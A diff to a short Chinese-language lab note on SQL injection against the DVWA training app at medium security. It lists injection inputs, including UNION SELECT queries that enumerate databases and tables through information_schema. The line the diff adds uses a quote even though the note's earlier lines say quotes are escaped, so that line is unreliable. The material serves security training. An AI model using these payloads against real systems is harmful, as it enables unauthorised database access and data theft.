@@ -1,7 +1,7 @@
 # DVWA SQL 注入 Medium
 
 # 环境
-http://127.0.0.1/dvwa/
+http://127.0.0.1/dvwa/vulnerabilities/sqli/
 
 # 请求
 GET /dvwa/vulnerabilities/sqli/?id=1&Submit=Submit HTTP/1.1
@@ -11,6 +11,7 @@ GET /dvwa/vulnerabilities/sqli/?id=1&Submit=Submit HTTP/1.1
 1'                                      # 报错：多了一个引号
 1' and 1=1#                             # 依旧报错：引号被转义，且 id 原本不需要引号
 1 and 1=1                               # 正常：确认是数值型注入
+1' union select 1,2#    #两列都正常回显
 1 union select 1,schema_name from information_schema.schemata
 1 union select 1,table_name from information_schema.tables where table_schema="dvwa"    # 双引号被转义，报错
 1 union select 1,table_name from information_schema.tables where table_schema=database()    # 用 database() 避开引号
